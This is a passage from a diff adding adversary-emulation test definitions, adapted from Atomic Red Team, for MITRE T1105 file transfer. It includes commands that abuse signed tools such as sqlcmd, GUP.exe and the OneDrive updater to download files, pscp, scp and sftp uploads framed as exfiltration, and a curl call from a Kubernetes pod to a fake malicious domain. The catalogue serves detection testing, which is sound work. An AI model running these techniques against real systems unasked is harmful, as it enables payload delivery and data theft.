+      triage: curl or wget fetching a script followed by chmod +x and execution (curl | bash patterns).
+      false_positives: Installers that use curl | bash.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 85d72692-7241-4be2-a804-9a73efa94235
+    name: File downloaded with nimgrab.exe
+    description: Downloads a file with nimgrab.exe, a small downloader shipped with the Nim compiler.
+    source:
+      type: art
+      art_guid: b1729c57-9384-4d1c-9b99-9b220afb384e
+      art_name: Nimgrab - Transfer Files
+      changes: The download URL is pinned to a fixed ART commit instead of master; fixes ART's destination, which
+        is a PowerShell path ($env:TEMP) inside a cmd test; nimgrab comes from the hash-pinned manifest; success and
+        cleanup are checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      remote_file:
+        description: File to download.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/LICENSE.txt
+      destination_path:
+        description: Where the file is saved.
+        type: path
+        default: '%TEMP%\simtest-license.txt'
+    dependencies:
+      - tool: nim
+      - check: try { Invoke-WebRequest -Uri "#{remote_file}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null;
+          exit 0 } catch { exit 1 }
+        shell: powershell
+        description: The download URL is reachable
+    execute:
+      shell: cmd
+      command: |
+        cmd /c "#{tool:nim}" #{remote_file} "#{destination_path}"
+        if not exist "#{destination_path}" exit /b 1
+    success_criteria: nimgrab downloads the file to destination_path.
+    cleanup:
+      shell: cmd
+      command: |
+        del /q "#{destination_path}" >nul 2>&1
+      verify: |
+        if exist "#{destination_path}" exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: nimgrab.exe or other unusual binaries making HTTP requests and writing files.
+      false_positives: Nim developers.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: b47d6b54-f0ba-42ae-b209-61d6d5a212d0
+    name: File downloaded with powershell.exe iwr from cmd
+    description: Starts powershell.exe from cmd with an Invoke-WebRequest (iwr) download on the command line.
+    source:
+      type: art
+      art_guid: c01cad7f-7a4c-49df-985e-b190dcf6a279
+      art_name: iwr or Invoke Web-Request download
+      changes: The download URL is pinned to a fixed ART commit instead of master; runs without admin rights, which
+        it does not need; success and cleanup are checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      remote_file:
+        description: File to download.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/LICENSE.txt
+      local_path:
+        description: Where the file is saved.
+        type: path
+        default: '%temp%\simtest-license.txt'
+    dependencies:
+      - check: try { Invoke-WebRequest -Uri "#{remote_file}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null;
+          exit 0 } catch { exit 1 }
+        shell: powershell
+        description: The download URL is reachable
+    execute:
+      shell: cmd
+      command: |
+        powershell.exe iwr -URI #{remote_file} -Outfile "#{local_path}" -UseBasicParsing
+        if not exist "#{local_path}" exit /b 1
+    success_criteria: iwr downloads the file to local_path.
+    cleanup:
+      shell: cmd
+      command: |
+        del /q "#{local_path}" >nul 2>&1
+      verify: |
+        if exist "#{local_path}" exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: powershell.exe command lines containing iwr, Invoke-WebRequest or wget with -OutFile.
+      false_positives: Admin scripts.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: d71c5da1-1936-45fa-b14c-3057f3c6dd88
+    name: File downloaded and unzipped with Notepad++'s GUP.exe
+    description: Abuses GUP.exe, the Notepad++ updater, to download a zip from an arbitrary URL, check its SHA-256
+      and unzip it. The default is ART's sample zip on getsamplefiles.com.
+    source:
+      type: art
+      art_guid: 66ee226e-64cb-4dae-80e3-5bf5763e4a51
+      art_name: Arbitrary file download using the Notepad++ GUP.exe binary
+      changes: GUP.exe comes from the hash-pinned manifest; unzips into its own folder in %TEMP% instead of C:\Temp;
+        success checks the unzipped folder exists; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      target_file_url:
+        description: Zip to download.
+        type: url
+        default: https://getsamplefiles.com/download/zip/sample-2.zip
+      target_file_sha256:
+        description: SHA-256 GUP checks the zip against.
+        type: string
+        default: CAC4D26F32CA629DFB10FE614ED00EB1066A0C0011386290D3426C3DE2E53AC6
+      output_folder:
+        description: Folder the zip is unpacked into.
+        type: path
+        default: '%TEMP%\simtest-gup'
+    dependencies:
+      - tool: gup
+      - check: try { Invoke-WebRequest -Uri "#{target_file_url}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null;
+          exit 0 } catch { exit 1 }
+        shell: powershell
+        description: The download URL is reachable
+    execute:
+      shell: cmd
+      command: |
+        mkdir "#{output_folder}" 2>nul
+        for %%F in ("#{tool:gup}") do cd /d "%%~dpF"
+        GUP.exe -unzipTo "" "#{output_folder}" "Sample #{target_file_url} #{target_file_sha256}"
+        if not exist "#{output_folder}\Sample" exit /b 1
+    success_criteria: GUP downloads the zip, verifies its hash and unzips it into output_folder\Sample.
+    cleanup:
+      shell: cmd
+      command: rmdir /s /q "#{output_folder}" >nul 2>nul
+      verify: if exist "#{output_folder}" (exit /b 1) else (exit /b 0)
+    analyst_notes:
+      triage: GUP.exe run outside the Notepad++ folder, or making requests to hosts other than notepad-plus-plus.org.
+      false_positives: Notepad++ updates.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 97342500-cdd0-4065-b20c-28e3226b294f
+    name: File downloaded with nscurl (macOS)
+    description: Downloads a file with nscurl, a macOS networking diagnostic tool, ignoring certificate errors (-k).
+    source:
+      type: art
+      art_guid: 5bcefe5f-3f30-4f1c-a61a-8d7db3f4450c
+      art_name: File download via nscurl
+      changes: The download URL is pinned to a fixed ART commit instead of master; the file goes to /tmp; success
+        and cleanup are checked.
+    platforms:
+      - macos
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      remote_file:
+        description: File to download.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/LICENSE.txt
+      destination_path:
+        description: Where the file is saved.
+        type: path
+        default: /tmp/simtest-license.txt
+    execute:
+      shell: sh
+      command: |
+        nscurl -k "#{remote_file}" -o "#{destination_path}" || exit 1
+        [ -f "#{destination_path}" ] || exit 1
+    success_criteria: nscurl downloads the file to destination_path.
+    cleanup:
+      shell: sh
+      command: rm -rf "#{destination_path}"
+      verify: '[ ! -e "#{destination_path}" ]'
+    analyst_notes:
+      triage: nscurl making requests outside development work.
+      false_positives: Developers.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 78637414-9a2b-4ee3-89e6-e222f76b9dc6
+    name: File downloaded with sqlcmd.exe -i
+    description: Uses sqlcmd.exe's input-file option with a URL, which makes it fetch the remote file and write it
+      out, a signed-binary download.
+    source:
+      type: art
+      art_guid: 6934c16e-0b3a-4e7f-ab8c-c414acd32181
+      art_name: File Download with Sqlcmd.exe
+      changes: The download URL is pinned to a fixed ART commit instead of master; the output goes to %TEMP% instead
+        of the root of C:; skipped where sqlcmd is missing; runs without admin rights; success and cleanup are checked.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      remote_url:
+        description: File to download.
+        type: url
+        default: https://github.com/redcanaryco/atomic-red-team/raw/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1105/src/T1105.zip
+      local_file_path:
+        description: Where the file is saved.
+        type: path
+        default: $env:TEMP\simtest-T1105.zip
+    dependencies:
+      - check: if (Get-Command sqlcmd -ErrorAction SilentlyContinue) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: sqlcmd is installed
+      - check: try { Invoke-WebRequest -Uri "#{remote_url}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null;
+          exit 0 } catch { exit 1 }
+        shell: powershell
+        description: The download URL is reachable
+    execute:
+      shell: powershell
+      command: |
+        sqlcmd -i #{remote_url} -o "#{local_file_path}"
+        if (-not (Test-Path "#{local_file_path}")) { Write-Error "sqlcmd wrote no file"; exit 1 }
+    success_criteria: sqlcmd fetches the URL and writes local_file_path.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "#{local_file_path}" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "#{local_file_path}")) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: sqlcmd.exe with http(s) URLs as input.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: c42de4bb-91d5-4510-b644-b743b42ce42a
+    name: File pushed to an SSH server with PuTTY pscp
+    description: Creates a 1 MB file and uploads it with PuTTY's pscp using a password, as attackers do to move data
+      off a host. Set --arg target_location=<host> --arg scp_user=<user> --arg hostkey=<SSH host key fingerprint>,
+      and the password in SIMTEST_SSH_PASSWORD. Cleanup removes the remote copy with plink.
+    source:
+      type: art
+      art_guid: c82b1e60-c549-406f-9b00-0a8ae31c9cfe
+      art_name: Remote File Copy using PSCP
+      changes: The password comes from an environment variable instead of an input with a default; the host key is
+        pinned with -hostkey (ART pipes 'y' into pscp, which saves the key in the registry); pscp and plink come from
+        the hash-pinned manifest; the file is created in %TEMP%; cleanup removes the local and remote copies and is
+        verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      scp_user:
+        description: Account on the SSH server.
+        type: string
+        default: simtest
+      scp_port:
+        description: SSH port.
+        type: string
+        default: '22'
+      exfil_package:
+        description: File to create and upload.
+        type: path
+        default: '%TEMP%\simtest_T1105_scp.zip'
+      target_location:
+        description: SSH server. Required.
+        type: string
+        default: ''
+      target_filename:
+        description: File name on the server.
+        type: string
+        default: simtest_T1105_scp.zip
+      hostkey:
+        description: SSH host key fingerprint of the server (as pscp -hostkey expects). Required.
+        type: string
+        default: ''
+    dependencies:
+      - tool: pscp
+      - tool: plink
+      - check: |
+          if "#{target_location}"=="" exit /b 1
+          if "#{hostkey}"=="" exit /b 1
+          if not defined SIMTEST_SSH_PASSWORD exit /b 1
+          exit /b 0
+        shell: cmd
+        description: target_location, hostkey and SIMTEST_SSH_PASSWORD are set
+    execute:
+      shell: cmd
+      command: |
+        fsutil file createnew "#{exfil_package}" 1048576 || exit /b 1
+        "#{tool:pscp}" -batch -hostkey "#{hostkey}" -P #{scp_port} -pw "%SIMTEST_SSH_PASSWORD%" "#{exfil_package}" #{scp_user}@#{target_location}:#{target_filename} || exit /b 1
+    success_criteria: pscp uploads the file to the target.
+    cleanup:
+      shell: cmd
+      command: |
+        del /f /q "#{exfil_package}" >nul 2>&1
+        "#{tool:plink}" -batch -hostkey "#{hostkey}" -P #{scp_port} -pw "%SIMTEST_SSH_PASSWORD%" #{scp_user}@#{target_location} rm -f #{target_filename} >nul 2>&1
+      verify: |
+        if exist "#{exfil_package}" exit /b 1
+        "#{tool:plink}" -batch -hostkey "#{hostkey}" -P #{scp_port} -pw "%SIMTEST_SSH_PASSWORD%" #{scp_user}@#{target_location} test -e #{target_filename} >nul 2>&1 && exit /b 1
+        exit /b 0
+    analyst_notes:
+      triage: pscp.exe or plink.exe on endpoints, especially with -pw on the command line.
+      false_positives: Administrators using PuTTY tools.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: b2e0410e-a478-47c3-9046-46c36768565e
+    name: File pushed to a remote host with the Windows scp.exe
+    description: Creates a file and copies it to a remote host with the OpenSSH scp.exe that ships with Windows. Set
+      --arg remote_host=<host> and --arg username=<user>; the test uses key-based SSH with BatchMode, creates its
+      own test file, and removes the copies on both ends.
+    source:
+      type: art
+      art_guid: 2a4b0d29-e5dd-4b66-b729-07423ba1cd9d
+      art_name: Windows push file using scp.exe
+      changes: Uses key-based SSH with BatchMode so it runs unattended; creates its own test files on both ends instead
+        of expecting them to exist; runs without admin rights; skipped until a remote host is set; success checks
+        the copy arrived; cleanup removes both copies and is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      remote_host:
+        description: SSH host to copy to or from. Required.
+        type: string
+        default: ''
+      username:
+        description: Account on the remote host (key-based SSH).
+        type: string
+        default: simtest
+      local_path:
+        description: Local folder for the test file.
+        type: path
+        default: $env:TEMP\simtest-scp
+      file_name:
+        description: Test file name.
+        type: string
+        default: simtest-T1105.txt
+      remote_path:
+        description: Remote folder.
+        type: path
+        default: /tmp/
+    dependencies:
+      - check: if (Get-Command scp -ErrorAction SilentlyContinue) { exit 0 } else { exit 1 }
+        install: Add-WindowsCapability -Online -Name OpenSSH.Client~~~~0.0.1.0
+        shell: powershell
+        description: The OpenSSH client (scp, sftp, ssh) is installed (install step adds the Windows capability)
+      - check: if ("#{remote_host}") { ssh -o BatchMode=yes -o ConnectTimeout=10 "#{username}@#{remote_host}" true;
+          exit $LASTEXITCODE } else { exit 1 }
+        shell: powershell
+        description: remote_host is set and key-based SSH to it works without a prompt
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "#{local_path}" | Out-Null
+        Set-Content -Path "#{local_path}\#{file_name}" -Value "SimTest"
+        scp.exe -o BatchMode=yes "#{local_path}\#{file_name}" "#{username}@#{remote_host}:#{remote_path}"
+        if ($LASTEXITCODE -ne 0) { Write-Error "scp failed"; exit 1 }
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" test -f "#{remote_path}/#{file_name}"
+        if ($LASTEXITCODE -ne 0) { Write-Error "the file did not arrive"; exit 1 }
+    success_criteria: scp.exe copies the file and it exists on the remote host.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "#{local_path}" -Recurse -Force -ErrorAction SilentlyContinue
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" rm -rf "#{remote_path}/#{file_name}" 2>$null
+      verify: |
+        if (Test-Path "#{local_path}") { exit 1 }
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" test -e "#{remote_path}/#{file_name}"
+        if ($LASTEXITCODE -eq 0) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: scp.exe, sftp.exe or ssh.exe on Windows endpoints connecting to unusual hosts.
+      false_positives: Administrators and developers.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 33373e01-d07e-4dd6-9e71-d6dffb61bb64
+    name: File pulled from a remote host with the Windows scp.exe
+    description: Copies a file from a remote host with the OpenSSH scp.exe that ships with Windows. Set --arg remote_host=<host>
+      and --arg username=<user>; the test uses key-based SSH with BatchMode, creates its own test file, and removes
+      the copies on both ends.
+    source:
+      type: art
+      art_guid: 401667dc-05a6-4da0-a2a7-acfe4819559c
+      art_name: Windows pull file using scp.exe
+      changes: Uses key-based SSH with BatchMode so it runs unattended; creates its own test files on both ends instead
+        of expecting them to exist; runs without admin rights; skipped until a remote host is set; success checks
+        the copy arrived; cleanup removes both copies and is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      remote_host:
+        description: SSH host to copy to or from. Required.
+        type: string
+        default: ''
+      username:
+        description: Account on the remote host (key-based SSH).
+        type: string
+        default: simtest
+      remote_path:
+        description: Remote file to pull.
+        type: path
+        default: /tmp/simtest-T1105.txt
+      local_path:
+        description: Local folder to pull into.
+        type: path
+        default: $env:TEMP\simtest-scp-pull
+    dependencies:
+      - check: if (Get-Command scp -ErrorAction SilentlyContinue) { exit 0 } else { exit 1 }
+        install: Add-WindowsCapability -Online -Name OpenSSH.Client~~~~0.0.1.0
+        shell: powershell
+        description: The OpenSSH client (scp, sftp, ssh) is installed (install step adds the Windows capability)
+      - check: if ("#{remote_host}") { ssh -o BatchMode=yes -o ConnectTimeout=10 "#{username}@#{remote_host}" true;
+          exit $LASTEXITCODE } else { exit 1 }
+        shell: powershell
+        description: remote_host is set and key-based SSH to it works without a prompt
+    execute:
+      shell: powershell
+      command: |
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" "echo SimTest > #{remote_path}"
+        if ($LASTEXITCODE -ne 0) { Write-Error "could not create the remote test file"; exit 1 }
+        New-Item -ItemType Directory -Force -Path "#{local_path}" | Out-Null
+        scp.exe -o BatchMode=yes "#{username}@#{remote_host}:#{remote_path}" "#{local_path}"
+        if ($LASTEXITCODE -ne 0 -or -not (Get-ChildItem "#{local_path}")) { Write-Error "scp failed"; exit 1 }
+    success_criteria: scp.exe copies the file and it exists locally.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "#{local_path}" -Recurse -Force -ErrorAction SilentlyContinue
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" rm -rf "#{remote_path}" 2>$null
+      verify: |
+        if (Test-Path "#{local_path}") { exit 1 }
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" test -e "#{remote_path}"
+        if ($LASTEXITCODE -eq 0) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: scp.exe, sftp.exe or ssh.exe on Windows endpoints connecting to unusual hosts.
+      false_positives: Administrators and developers.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 05e1cbda-2b31-4bcf-836e-c689d81ee622
+    name: File pushed to a remote host with the Windows sftp.exe
+    description: Creates a file and uploads it with the OpenSSH sftp.exe that ships with Windows, using a batch file
+      of sftp commands. Set --arg remote_host=<host> and --arg username=<user>; the test uses key-based SSH with BatchMode,
+      creates its own test file, and removes the copies on both ends.
+    source:
+      type: art
+      art_guid: 205e676e-0401-4bae-83a5-94b8c5daeb22
+      art_name: Windows push file using sftp.exe
+      changes: Uses key-based SSH with BatchMode so it runs unattended; creates its own test files on both ends instead
+        of expecting them to exist; runs without admin rights; skipped until a remote host is set; success checks
+        the copy arrived; cleanup removes both copies and is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      remote_host:
+        description: SSH host to copy to or from. Required.
+        type: string
+        default: ''
+      username:
+        description: Account on the remote host (key-based SSH).
+        type: string
+        default: simtest
+      local_path:
+        description: Local folder for the test file.
+        type: path
+        default: $env:TEMP\simtest-sftp
+      file_name:
+        description: Test file name.
+        type: string
+        default: simtest-T1105-sftp.txt
+      remote_path:
+        description: Remote folder.
+        type: path
+        default: /tmp
+    dependencies:
+      - check: if (Get-Command scp -ErrorAction SilentlyContinue) { exit 0 } else { exit 1 }
+        install: Add-WindowsCapability -Online -Name OpenSSH.Client~~~~0.0.1.0
+        shell: powershell
+        description: The OpenSSH client (scp, sftp, ssh) is installed (install step adds the Windows capability)
+      - check: if ("#{remote_host}") { ssh -o BatchMode=yes -o ConnectTimeout=10 "#{username}@#{remote_host}" true;
+          exit $LASTEXITCODE } else { exit 1 }
+        shell: powershell
+        description: remote_host is set and key-based SSH to it works without a prompt
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "#{local_path}" | Out-Null
+        Set-Content -Path "#{local_path}\#{file_name}" -Value "SimTest"
+        Set-Content -Path "#{local_path}\sftp-batch.txt" -Value "put `"#{local_path}\#{file_name}`" #{remote_path}/#{file_name}"
+        sftp.exe -o BatchMode=yes -b "#{local_path}\sftp-batch.txt" "#{username}@#{remote_host}"
+        if ($LASTEXITCODE -ne 0) { Write-Error "sftp failed"; exit 1 }
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" test -f "#{remote_path}/#{file_name}"
+        if ($LASTEXITCODE -ne 0) { Write-Error "the file did not arrive"; exit 1 }
+    success_criteria: sftp.exe uploads the file and it exists on the remote host.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "#{local_path}" -Recurse -Force -ErrorAction SilentlyContinue
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" rm -rf "#{remote_path}/#{file_name}" 2>$null
+      verify: |
+        if (Test-Path "#{local_path}") { exit 1 }
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" test -e "#{remote_path}/#{file_name}"
+        if ($LASTEXITCODE -eq 0) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: scp.exe, sftp.exe or ssh.exe on Windows endpoints connecting to unusual hosts.
+      false_positives: Administrators and developers.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 84dc93b0-4264-4577-83d1-7a9da142cabd
+    name: File pulled from a remote host with the Windows sftp.exe
+    description: Downloads a file from a remote host with the OpenSSH sftp.exe that ships with Windows. Set --arg
+      remote_host=<host> and --arg username=<user>; the test uses key-based SSH with BatchMode, creates its own test
+      file, and removes the copies on both ends.
+    source:
+      type: art
+      art_guid: 3d25f1f2-55cb-4a41-a523-d17ad4cfba19
+      art_name: Windows pull file using sftp.exe
+      changes: Uses key-based SSH with BatchMode so it runs unattended; creates its own test files on both ends instead
+        of expecting them to exist; runs without admin rights; skipped until a remote host is set; success checks
+        the copy arrived; cleanup removes both copies and is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      remote_host:
+        description: SSH host to copy to or from. Required.
+        type: string
+        default: ''
+      username:
+        description: Account on the remote host (key-based SSH).
+        type: string
+        default: simtest
+      remote_path:
+        description: Remote file to pull.
+        type: path
+        default: /tmp/simtest-T1105-pull.txt
+      local_path:
+        description: Local folder to pull into.
+        type: path
+        default: $env:TEMP\simtest-sftp-pull
+    dependencies:
+      - check: if (Get-Command scp -ErrorAction SilentlyContinue) { exit 0 } else { exit 1 }
+        install: Add-WindowsCapability -Online -Name OpenSSH.Client~~~~0.0.1.0
+        shell: powershell
+        description: The OpenSSH client (scp, sftp, ssh) is installed (install step adds the Windows capability)
+      - check: if ("#{remote_host}") { ssh -o BatchMode=yes -o ConnectTimeout=10 "#{username}@#{remote_host}" true;
+          exit $LASTEXITCODE } else { exit 1 }
+        shell: powershell
+        description: remote_host is set and key-based SSH to it works without a prompt
+    execute:
+      shell: powershell
+      command: |
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" "echo SimTest > #{remote_path}"
+        if ($LASTEXITCODE -ne 0) { Write-Error "could not create the remote test file"; exit 1 }
+        New-Item -ItemType Directory -Force -Path "#{local_path}" | Out-Null
+        sftp.exe -o BatchMode=yes "#{username}@#{remote_host}:#{remote_path}" "#{local_path}"
+        if ($LASTEXITCODE -ne 0 -or -not (Get-ChildItem "#{local_path}")) { Write-Error "sftp failed"; exit 1 }
+    success_criteria: sftp.exe downloads the file and it exists locally.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "#{local_path}" -Recurse -Force -ErrorAction SilentlyContinue
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" rm -rf "#{remote_path}" 2>$null
+      verify: |
+        if (Test-Path "#{local_path}") { exit 1 }
+        ssh -o BatchMode=yes "#{username}@#{remote_host}" test -e "#{remote_path}"
+        if ($LASTEXITCODE -eq 0) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: scp.exe, sftp.exe or ssh.exe on Windows endpoints connecting to unusual hosts.
+      false_positives: Administrators and developers.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 45d793e7-215d-42cc-bc5d-44f491836552
+    name: File downloaded through the OneDrive Standalone Updater
+    description: Points the OneDrive Standalone Updater's update-configuration values at an arbitrary URL in the registry
+      and runs the updater, which then downloads from that URL.
+    source:
+      type: art
+      art_guid: 3dd6a6cf-9c78-462c-bd75-e9b54fc8925b
+      art_name: Download a file with OneDrive Standalone Updater
+      changes: The download URL is pinned to a fixed ART commit instead of master; the runner records the UpdateOfficeConfig
+        values and restores them exactly (ART deletes the key); skipped where the updater is missing; success checks
+        the updater ran; cleanup of its config file is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      remote_url:
+        description: URL the updater is pointed at.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/LICENSE.txt
+      onedrive_path:
+        description: Path to OneDriveStandaloneUpdater.exe.
+        type: path
+        default: $env:LOCALAPPDATA\Microsoft\OneDrive\OneDriveStandaloneUpdater.exe
+    dependencies:
+      - check: if (Test-Path "#{onedrive_path}") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: OneDriveStandaloneUpdater.exe exists
+      - check: try { Invoke-WebRequest -Uri "#{remote_url}" -Method Head -UseBasicParsing -TimeoutSec 15 | Out-Null;
+          exit 0 } catch { exit 1 }
+        shell: powershell
+        description: The download URL is reachable
+    registry:
+      - key: HKCU\Software\Microsoft\OneDrive\UpdateOfficeConfig
+        value: UpdateRingSettingURLFromOC
+      - key: HKCU\Software\Microsoft\OneDrive\UpdateOfficeConfig
+        value: ODSUUpdateXMLUrlFromOC
+      - key: HKCU\Software\Microsoft\OneDrive\UpdateOfficeConfig
+        value: UpdateXMLUrlFromOC
+      - key: HKCU\Software\Microsoft\OneDrive\UpdateOfficeConfig
+        value: UpdateOfficeConfigTimestamp
+    execute:
+      shell: powershell
+      command: |
+        New-Item -Path "HKCU:\Software\Microsoft\OneDrive\UpdateOfficeConfig" -Force | Out-Null
+        Set-ItemProperty -Path "HKCU:\Software\Microsoft\OneDrive\UpdateOfficeConfig" -Name "UpdateRingSettingURLFromOC" -Value "#{remote_url}" -Type String -Force
+        Set-ItemProperty -Path "HKCU:\Software\Microsoft\OneDrive\UpdateOfficeConfig" -Name "ODSUUpdateXMLUrlFromOC" -Value "#{remote_url}" -Type String -Force
+        Set-ItemProperty -Path "HKCU:\Software\Microsoft\OneDrive\UpdateOfficeConfig" -Name "UpdateXMLUrlFromOC" -Value "#{remote_url}" -Type String -Force
+        Set-ItemProperty -Path "HKCU:\Software\Microsoft\OneDrive\UpdateOfficeConfig" -Name "UpdateOfficeConfigTimestamp" -Value 99999999999 -Type QWord -Force
+        try { $p = Start-Process -FilePath "#{onedrive_path}" -PassThru -Wait -ErrorAction Stop } catch { Write-Error $_; exit 1 }
+    success_criteria: The registry values point at the URL and the updater runs to completion.
+    cleanup:
+      shell: powershell
+      command: Remove-Item -Path "$env:LOCALAPPDATA\Microsoft\OneDrive\StandaloneUpdater\PreSignInSettingsConfig.json"
+        -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:LOCALAPPDATA\Microsoft\OneDrive\StandaloneUpdater\PreSignInSettingsConfig.json")
+        { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Writes to OneDrive\UpdateOfficeConfig URL values, and OneDriveStandaloneUpdater.exe contacting non-Microsoft
+        hosts.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1105/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1105/T1105.yaml
+
+  - id: 60a8a4e9-b327-4556-bf34-395db130665d
+    name: Insecure curl request from a Kubernetes pod
+    description: Starts a short-lived pod with the curl image and makes an HTTPS request with certificate checking
+      turned off (-k), as attackers do from compromised containers. The default URL is ART's non-existent domain,
+      so the request itself fails; the pod and the curl attempt are what matters.
+    source:
+      type: art
+      art_guid: 7e2ad0db-1efa-4af2-a77c-bc6e87d7b3f3
+      art_name: Curl Insecure Connection from a Pod
+      changes: Listed under Linux and macOS (the machines kubectl runs from) because ATT&CK lists no Containers platform
+        for T1105; runs without a TTY so it works unattended; checks permission to create pods first; success checks
+        curl actually ran in the pod (its own exit code is reported, since the default domain does not exist); cleanup
+        removes a leftover pod.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      pod_name:
+        description: Temporary pod name.
+        type: string
+        default: simtest-insecure-curl
+      remote_url:
+        description: URL requested from the pod.
+        type: url
+        default: https://malicious-apt.com
+      image_name:
+        description: Container image with curl.
+        type: string
